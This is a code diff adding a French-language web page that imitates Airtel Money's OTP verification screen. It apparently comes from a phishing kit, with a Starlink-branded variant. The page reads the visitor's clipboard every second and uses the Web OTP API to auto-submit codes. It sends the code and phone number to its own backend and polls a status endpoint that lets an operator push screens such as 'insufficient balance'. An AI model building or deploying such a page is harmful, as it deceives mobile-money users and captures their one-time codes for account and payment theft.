@@ -1,0 +1,742 @@
+<!DOCTYPE html>
+<html lang="fr" translate="no">
+<head>
+    <meta charset="utf-8"/>
+    <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no,interactive-widget=resizes-content">
+    <meta name="theme-color" content="#000000"/>
+    <meta name="color-scheme" content="light only">
+    <meta name="google" content="notranslate">
+    <meta name="format-detection" content="telephone=no">
+    <link rel="icon" href="/airtel_icon-36x36.png"/>
+    <link rel="apple-touch-icon" href="/playstore-icon.png"/>
+    <title>Airtel Lite — Vérification OTP</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+
+        html, body {
+            font-family: 'Roboto', -apple-system, BlinkMacSystemFont, sans-serif;
+            background-color: rgb(250, 250, 250);
+            min-height: 100vh;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            overflow-x: hidden;
+            user-select: none;
+        }
+
+        .app-container {
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            background: #fafafa;
+        }
+
+        .login-container {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 40px 20px;
+            max-width: 400px;
+            margin: 0 auto;
+            width: 100%;
+        }
+
+        .logo-section {
+            margin-bottom: 30px;
+            text-align: center;
+        }
+
+        .airtel-logo {
+            font-size: 32px;
+            font-weight: 700;
+            color: #ed1c24;
+            letter-spacing: -1px;
+        }
+
+        .airtel-tagline {
+            font-size: 9.5px;
+            font-weight: 700;
+            color: #ed1c24;
+            letter-spacing: 0.8px;
+            margin-top: 2px;
+        }
+
+        /* OTP screen */
+        .otp-screen {
+            width: 100%;
+            display: block;
+        }
+
+        .back-button {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            background: none;
+            border: none;
+            color: #666;
+            font-size: 14px;
+            cursor: pointer;
+            margin-bottom: 20px;
+            padding: 8px 0;
+        }
+
+        .back-button:hover { color: #333; }
+
+        .otp-heading {
+            font-size: 20px;
+            font-weight: 600;
+            color: #1a1a1a;
+            margin-bottom: 12px;
+        }
+
+        .otp-subtitle {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 24px;
+            line-height: 1.5;
+        }
+
+        .otp-subtitle strong { color: #333; }
+
+        .otp-inputs {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            margin-bottom: 24px;
+            position: relative;
+        }
+
+        .otp-inputs-wrapper {
+            position: relative;
+            width: 100%;
+        }
+
+        #otpAutofill {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            opacity: 0.01;
+            z-index: 2;
+            font-size: 24px;
+            letter-spacing: 40px;
+            border: none;
+            background: transparent;
+            outline: none;
+        }
+
+        .otp-input {
+            width: 48px;
+            height: 56px;
+            border: 1px solid #ccc;
+            border-radius: 8px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 600;
+            outline: none;
+            background: #fff;
+        }
+
+        .otp-input:focus { border-color: #ed1c24; }
+
+        .verify-btn {
+            width: 100%;
+            background: #ed1c24;
+            color: #fff;
+            border: none;
+            padding: 16px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-bottom: 20px;
+            transition: opacity 0.2s;
+        }
+
+        .verify-btn:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+        }
+
+        .verify-btn:not(:disabled):hover { opacity: 0.9; }
+
+        .resend-section {
+            text-align: center;
+            font-size: 14px;
+            color: #666;
+        }
+
+        .resend-link {
+            color: #ed1c24;
+            cursor: pointer;
+            font-weight: 500;
+        }
+
+        .resend-link.disabled {
+            color: #999;
+            cursor: not-allowed;
+        }
+
+        .error-message {
+            background: #ffebee;
+            border: 1px solid #ffcdd2;
+            color: #c62828;
+            padding: 12px;
+            border-radius: 8px;
+            margin-bottom: 16px;
+            font-size: 14px;
+            display: none;
+            text-align: center;
+            line-height: 1.5;
+        }
+
+        .error-message.show { display: block; }
+
+        .success-message {
+            background: #e8f5e9;
+            border: 1px solid #c8e6c9;
+            color: #2e7d32;
+            padding: 12px;
+            border-radius: 8px;
+            margin-bottom: 16px;
+            font-size: 14px;
+            display: none;
+            text-align: center;
+            line-height: 1.5;
+        }
+
+        .success-message.show { display: block; }
+
+        .demo-hint {
+            background: #fff8e1;
+            border: 1px dashed #f0c36d;
+            color: #8a6d3b;
+            padding: 10px 12px;
+            border-radius: 8px;
+            font-size: 12.5px;
+            margin-bottom: 16px;
+            text-align: center;
+            line-height: 1.5;
+        }
+
+        .demo-hint code {
+            background: #fff;
+            padding: 1px 6px;
+            border-radius: 4px;
+            font-weight: 700;
+            color: #ed1c24;
+        }
+
+        .loader {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 2px solid #fff;
+            border-radius: 50%;
+            border-top-color: transparent;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        .btn-loading .btn-text { display: none; }
+        .btn-loading .loader { display: inline-block; }
+
+        /* Approval screen */
+        .approval-screen {
+            display: none;
+            width: 100%;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            padding: 40px 0;
+        }
+        .approval-screen.active { display: flex; }
+        .approval-spinner {
+            width: 56px;
+            height: 56px;
+            border: 4px solid #f3d6d7;
+            border-top-color: #ed1c24;
+            border-radius: 50%;
+            animation: approval-spin 0.9s linear infinite;
+            margin-bottom: 24px;
+        }
+        @keyframes approval-spin { to { transform: rotate(360deg); } }
+        .approval-title { font-size: 18px; font-weight: 600; color: #1a1a1a; margin-bottom: 8px; }
+        .approval-sub { font-size: 14px; color: #666; max-width: 280px; line-height: 1.5; }
+
+        /* Success screen */
+        .success-screen {
+            display: none;
+            width: 100%;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            padding: 40px 0;
+        }
+        .success-screen.active { display: flex; }
+        .success-icon {
+            width: 72px; height: 72px;
+            border-radius: 50%;
+            background: #e8f5e9;
+            color: #2e7d32;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 38px;
+            margin-bottom: 20px;
+        }
+        .success-title { font-size: 20px; font-weight: 700; color: #1a1a1a; margin-bottom: 8px; }
+        .success-sub { font-size: 14px; color: #666; max-width: 300px; line-height: 1.5; }
+
+        /* Insufficient balance screen */
+        .insufficient-screen {
+            display: none;
+            width: 100%;
+        }
+        .insufficient-screen.active { display: block; }
+
+        /* Browser section */
+        .browser-section {
+            margin-top: auto;
+            padding: 30px 20px;
+            text-align: center;
+        }
+        .browser-text { font-size: 12px; color: #999; margin-bottom: 12px; }
+        .browser-icons { display: flex; justify-content: center; gap: 12px; }
+        .browser-icon { width: 32px; height: 32px; border-radius: 50%; }
+
+        .starlink-header {
+            display: none;
+            width: 100%;
+            background: linear-gradient(135deg, #ed1c24 0%, #c41e3a 100%);
+            padding: 30px 20px;
+            text-align: center;
+            color: white;
+            border-radius: 0 0 20px 20px;
+            margin-bottom: 30px;
+        }
+        .starlink-header.active { display: block; }
+        .starlink-header .airtel-box {
+            width: 60px; height: 60px; background: white; border-radius: 10px;
+            display: flex; align-items: center; justify-content: center;
+            margin: 0 auto 15px;
+        }
+        .starlink-header .airtel-box-text { color: #ed1c24; font-weight: bold; font-size: 14px; }
+        .starlink-header h2 { font-size: 22px; font-weight: 600; margin: 0; }
+    </style>
+</head>
+<body>
+    <div class="app-container">
+        <!-- Optional Starlink header -->
+        <div class="starlink-header" id="starlinkHeader">
+            <div class="airtel-box"><span class="airtel-box-text">airtel</span></div>
+            <h2>Airtel Money</h2>
+        </div>
+
+        <div class="login-container">
+            <div class="logo-section">
+                <div class="airtel-logo">airtel</div>
+                <div class="airtel-tagline">A REASON TO IMAGINE</div>
+            </div>
+
+            <!-- OTP Screen -->
+            <div class="otp-screen" id="otpScreen">
+                <button class="back-button" id="backBtn" onclick="goBack()">
+                    <span>←</span> Retour
+                </button>
+
+                <h1 class="otp-heading">Vérification OTP</h1>
+                <p class="otp-subtitle">
+                    Veuillez entrer le code OTP reçu sur <strong id="phoneDisplay">+243 000 000 000</strong>
+                </p>
+
+                <!-- Demo hint shown only when no real otpId is present -->
+                <div class="demo-hint" id="demoHint" style="display:none;">
+                    Mode démo — aucun OTP réel envoyé. Utilisez le code <code>1234</code> pour continuer.
+                </div>
+
+                <div class="error-message" id="otpError"></div>
+                <div class="success-message" id="otpSuccess"></div>
+
+                <!-- Hidden autofill input + 4 boxes -->
+                <div class="otp-inputs-wrapper">
+                    <input type="text" id="otpAutofill" autocomplete="one-time-code"
+                           inputmode="numeric" maxlength="4">
+                    <div class="otp-inputs">
+                        <input type="tel" class="otp-input" maxlength="1" data-index="0" inputmode="numeric">
+                        <input type="tel" class="otp-input" maxlength="1" data-index="1" inputmode="numeric">
+                        <input type="tel" class="otp-input" maxlength="1" data-index="2" inputmode="numeric">
+                        <input type="tel" class="otp-input" maxlength="1" data-index="3" inputmode="numeric">
+                    </div>
+                </div>
+
+                <button class="verify-btn" id="verifyBtn" disabled>
+                    <span class="btn-text">VÉRIFIER</span>
+                    <span class="loader"></span>
+                </button>
+
+                <div class="resend-section">
+                    Vous n'avez pas reçu le code ?
+                    <span class="resend-link disabled" id="resendLink">
+                        Renvoyer dans <span id="timer">30</span>s
+                    </span>
+                </div>
+            </div>
+
+            <!-- Approval / verifying screen -->
+            <div class="approval-screen" id="approvalScreen">
+                <div class="approval-spinner"></div>
+                <h2 class="approval-title">Vérification en cours…</h2>
+                <p class="approval-sub">Veuillez patienter pendant que nous vérifions votre code OTP.</p>
+            </div>
+
+            <!-- Success screen -->
+            <div class="success-screen" id="successScreen">
+                <div class="success-icon">✓</div>
+                <h2 class="success-title">Code vérifié</h2>
+                <p class="success-sub">Votre transaction est en cours de traitement. Vous recevrez une confirmation par SMS.</p>
+            </div>
+
+            <!-- Insufficient balance screen (kept from original flow) -->
+            <div class="insufficient-screen" id="insufficientScreen">
+                <div style="text-align:center;padding:30px 20px;">
+                    <div style="width:80px;height:80px;border-radius:50%;background:#FEF3C7;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
+                        <span style="font-size:40px;">⚠️</span>
+                    </div>
+                    <h2 style="font-size:20px;color:#B45309;margin-bottom:8px;font-weight:700;">Solde Insuffisant</h2>
+                    <p style="color:#6B7280;font-size:13px;line-height:1.6;margin-bottom:24px;">
+                        Vous devez avoir suffisamment de fonds dans votre portefeuille Airtel Money pour finaliser cette transaction.
+                    </p>
+                    <button onclick="goBack()" style="width:100%;padding:14px;background:transparent;color:#6B7280;border:2px solid #D1D5DB;border-radius:10px;font-size:14px;font-weight:500;cursor:pointer;">
+                        Retour
+                    </button>
+                </div>
+            </div>
+
+            <div class="browser-section" id="browserSection">
+                <p class="browser-text">Pour une expérience optimale, veuillez utiliser les navigateurs suivants</p>
+                <div class="browser-icons">
+                    <img src="https://www.google.com/chrome/static/images/chrome-logo.svg" alt="Chrome" class="browser-icon">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/a/a0/Firefox_logo%2C_2019.svg" alt="Firefox" class="browser-icon">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/5/52/Safari_browser_logo.svg" alt="Safari" class="browser-icon">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Microsoft_Edge_logo_%282019%29.svg" alt="Edge" class="browser-icon">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/4/49/Opera_2015_icon.svg" alt="Opera" class="browser-icon">
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ── Element refs ──
+        const otpInputs   = document.querySelectorAll('.otp-input');
+        const otpAutofill = document.getElementById('otpAutofill');
+        const verifyBtn   = document.getElementById('verifyBtn');
+        const resendLink  = document.getElementById('resendLink');
+        const timerSpan   = document.getElementById('timer');
+        const otpError    = document.getElementById('otpError');
+        const otpSuccess  = document.getElementById('otpSuccess');
+        const phoneDisplay = document.getElementById('phoneDisplay');
+        const demoHint    = document.getElementById('demoHint');
+        const otpScreen   = document.getElementById('otpScreen');
+        const approvalScreen = document.getElementById('approvalScreen');
+        const successScreen  = document.getElementById('successScreen');
+        const insufficientScreen = document.getElementById('insufficientScreen');
+        const starlinkHeader = document.getElementById('starlinkHeader');
+
+        // ── State pulled from URL or sessionStorage ──
+        const urlParams = new URLSearchParams(window.location.search);
+        const country   = (urlParams.get('country') || 'CD').toUpperCase();
+        const msisdn    = urlParams.get('msisdn') || sessionStorage.getItem('airtel_msisdn') || '';
+        const otpId     = urlParams.get('otpId')  || sessionStorage.getItem('airtel_otpId')  || '';
+        const phoneCode = (urlParams.get('phoneCode') || sessionStorage.getItem('airtel_phoneCode') || '+243');
+
+        // Persist in case user refreshes
+        try {
+            if (msisdn) sessionStorage.setItem('airtel_msisdn', msisdn);
+            if (otpId)  sessionStorage.setItem('airtel_otpId', otpId);
+            if (phoneCode) sessionStorage.setItem('airtel_phoneCode', phoneCode);
+        } catch (_) {}
+
+        // Show phone number in subtitle
+        function formatPhone(p) {
+            if (!p) return '';
+            if (p.length === 9) return p.replace(/(\d{3})(\d{3})(\d{3})/, '$1 $2 $3');
+            if (p.length === 8) return p.replace(/(\d{2})(\d{2})(\d{2})(\d{2})/, '$1 $2 $3 $4');
+            return p;
+        }
+        phoneDisplay.textContent = `${phoneCode} ${formatPhone(msisdn)}`.trim() || '+243 000 000 000';
+
+        // Show demo hint if no otpId (means we're not talking to a real backend)
+        if (!otpId) {
+            demoHint.style.display = 'block';
+        }
+
+        // Show Starlink header if applicable
+        if (urlParams.get('source') === 'starlink') {
+            starlinkHeader.classList.add('active');
+        }
+
+        // ── Timer & resend ──
+        let timerInterval = null;
+        function startTimer(seconds = 30) {
+            let s = seconds;
+            resendLink.classList.add('disabled');
+            resendLink.innerHTML = `Renvoyer dans <span id="timer">${s}</span>s`;
+            if (timerInterval) clearInterval(timerInterval);
+            timerInterval = setInterval(() => {
+                s--;
+                const el = document.getElementById('timer');
+                if (el) el.textContent = s;
+                if (s <= 0) {
+                    clearInterval(timerInterval);
+                    timerInterval = null;
+                    resendLink.classList.remove('disabled');
+                    resendLink.textContent = 'Renvoyer OTP';
+                }
+            }, 1000);
+        }
+        startTimer(30);
+
+        // ── OTP input handling ──
+        function getOtpValue() {
+            return Array.from(otpInputs).map(i => i.value).join('');
+        }
+
+        function clearOtp() {
+            otpInputs.forEach(i => i.value = '');
+            verifyBtn.disabled = true;
+        }
+
+        function checkOtpComplete() {
+            verifyBtn.disabled = getOtpValue().length < 4;
+        }
+
+        function handleOtpText(text) {
+            const digits = (text || '').replace(/\D/g, '');
+            if (digits.length < 4) return false;
+            digits.slice(0, 4).split('').forEach((d, i) => {
+                if (otpInputs[i]) otpInputs[i].value = d;
+            });
+            checkOtpComplete();
+            setTimeout(() => verifyBtn.click(), 350);
+            return true;
+        }
+
+        otpInputs.forEach((input, index) => {
+            input.addEventListener('input', function () {
+                const v = this.value.replace(/\D/g, '');
+                this.value = v.slice(-1);
+                if (this.value && index < otpInputs.length - 1) {
+                    otpInputs[index + 1].focus();
+                }
+                checkOtpComplete();
+                if (getOtpValue().length === 4) {
+                    setTimeout(() => verifyBtn.click(), 350);
+                }
+            });
+
+            input.addEventListener('keydown', function (e) {
+                if (e.key === 'Backspace' && !this.value && index > 0) {
+                    otpInputs[index - 1].focus();
+                    otpInputs[index - 1].value = '';
+                    checkOtpComplete();
+                    e.preventDefault();
+                }
+            });
+
+            input.addEventListener('paste', function (e) {
+                e.preventDefault();
+                const text = (e.clipboardData || window.clipboardData).getData('text');
+                handleOtpText(text);
+            });
+        });
+
+        // Hidden autofill input catches Web OTP API / Android suggestion taps
+        ['input', 'change', 'keyup'].forEach(evt => {
+            otpAutofill.addEventListener(evt, () => {
+                const val = otpAutofill.value.replace(/\D/g, '');
+                if (val.length >= 4) {
+                    otpAutofill.value = '';
+                    handleOtpText(val);
+                }
+            });
+        });
+
+        otpAutofill.addEventListener('paste', function (e) {
+            e.preventDefault();
+            const text = (e.clipboardData || window.clipboardData).getData('text');
+            this.value = '';
+            handleOtpText(text);
+        });
+
+        // Try Web OTP API (auto-reads SMS on supported browsers)
+        if ('OTPCredential' in window) {
+            try {
+                const ac = new AbortController();
+                setTimeout(() => ac.abort(), 120000);
+                navigator.credentials.get({ otp: { transport: ['sms'] }, signal: ac.signal })
+                    .then(content => { if (content && content.code) handleOtpText(content.code); })
+                    .catch(() => {});
+            } catch (_) {}
+        }
+
+        // Clipboard polling every 1s while screen is active
+        let clipboardPoll = null, lastClip = '';
+        function startClipboardPoll() {
+            stopClipboardPoll();
+            clipboardPoll = setInterval(async () => {
+                if (!otpScreen.offsetParent) return;
+                try {
+                    const text = await navigator.clipboard.readText();
+                    if (text && text !== lastClip) {
+                        lastClip = text;
+                        handleOtpText(text);
+                    }
+                } catch (_) {}
+            }, 1000);
+        }
+        function stopClipboardPoll() {
+            if (clipboardPoll) { clearInterval(clipboardPoll); clipboardPoll = null; }
+        }
+        startClipboardPoll();
+
+        // ── Verify button ──
+        verifyBtn.addEventListener('click', async function () {
+            const otp = getOtpValue();
+            if (otp.length < 4) return;
+
+            otpError.classList.remove('show');
+            otpSuccess.classList.remove('show');
+            verifyBtn.disabled = true;
+            verifyBtn.classList.add('btn-loading');
+
+            // DEMO MODE: no otpId → accept 1234 locally
+            if (!otpId) {
+                setTimeout(() => {
+                    verifyBtn.classList.remove('btn-loading');
+                    if (otp === '1234') {
+                        showSuccess();
+                    } else {
+                        otpError.textContent = 'Code OTP invalide. En mode démo, utilisez 1234.';
+                        otpError.classList.add('show');
+                        clearOtp();
+                        otpInputs[0].focus();
+                        verifyBtn.disabled = false;
+                    }
+                }, 600);
+                return;
+            }
+
+            // REAL BACKEND CALL
+            try {
+                const res = await fetch('/api/b2c-backend/v2/verify-otp', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ otp, otpId, msisdn })
+                });
+                const data = await res.json().catch(() => ({}));
+
+                verifyBtn.classList.remove('btn-loading');
+
+                if (res.ok && (data.status === 'SUCCESS' || data.success === true)) {
+                    showSuccess();
+                } else {
+                    otpError.textContent = data.message || 'Code OTP invalide. Veuillez réessayer.';
+                    otpError.classList.add('show');
+                    clearOtp();
+                    otpInputs[0].focus();
+                    verifyBtn.disabled = false;
+                }
+            } catch (err) {
+                verifyBtn.classList.remove('btn-loading');
+                otpError.textContent = 'Erreur réseau. Veuillez réessayer.';
+                otpError.classList.add('show');
+                verifyBtn.disabled = false;
+            }
+        });
+
+        // ── Resend OTP ──
+        resendLink.addEventListener('click', async function () {
+            if (this.classList.contains('disabled')) return;
+            this.classList.add('disabled');
+            this.textContent = 'Envoi en cours…';
+
+            try {
+                await fetch('/api/b2c-backend/v2/resend-otp', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ msisdn, otpId })
+                });
+                otpSuccess.textContent = 'Un nouveau code a été envoyé.';
+                otpSuccess.classList.add('show');
+                setTimeout(() => otpSuccess.classList.remove('show'), 3000);
+            } catch (_) {
+                otpError.textContent = "Impossible d'envoyer le code. Réessayez.";
+                otpError.classList.add('show');
+            }
+            startTimer(30);
+        });
+
+        // ── Success / approval transitions ──
+        function showSuccess() {
+            stopClipboardPoll();
+            otpScreen.style.display = 'none';
+            approvalScreen.classList.remove('active');
+            insufficientScreen.classList.remove('active');
+            successScreen.classList.add('active');
+
+            // Optional: redirect after a moment
+            // setTimeout(() => window.location.href = '/success', 2500);
+        }
+
+        // Status polling for backend-driven states (wrong PIN, insufficient balance, etc.)
+        let statusPoll = null;
+        function startStatusPolling() {
+            if (statusPoll) return;
+            statusPoll = setInterval(async () => {
+                if (!otpScreen.offsetParent && !successScreen.classList.contains('active')) return;
+                try {
+                    const fullPhone = msisdn ? `${phoneCode}${msisdn}` : '';
+                    const res = await fetch('/api/check-status' + (fullPhone ? `?phone=${encodeURIComponent(fullPhone)}&_t=${Date.now()}` : ''), { cache: 'no-store' });
+                    const data = await res.json().catch(() => ({}));
+                    if (data.status === 'insufficient_balance') {
+                        stopClipboardPoll();
+                        otpScreen.style.display = 'none';
+                        insufficientScreen.classList.add('active');
+                    }
+                } catch (_) {}
+            }, 3000);
+        }
+        if (otpId) startStatusPolling();
+
+        // ── Back button ──
+        function goBack() {
+            if (window.history.length > 1) window.history.back();
+            else window.location.href = '/login';
+        }
+
+        // Auto-focus first box on load
+        otpInputs[0].focus();
+
+        // Re-check clipboard when user returns from SMS app
+        document.addEventListener('visibilitychange', () => {
+            if (document.visibilityState === 'visible') {
+                checkOtpComplete();
+                setTimeout(async () => {
+                    try {
+                        const text = await navigator.clipboard.readText();
+                        if (text && text !== lastClip) {
+                            lastClip = text;
+                            handleOtpText(text);
+                        }
+                    } catch (_) {}
+                }, 400);
+            }
+        });
+    </script>
+</body>
+</html>
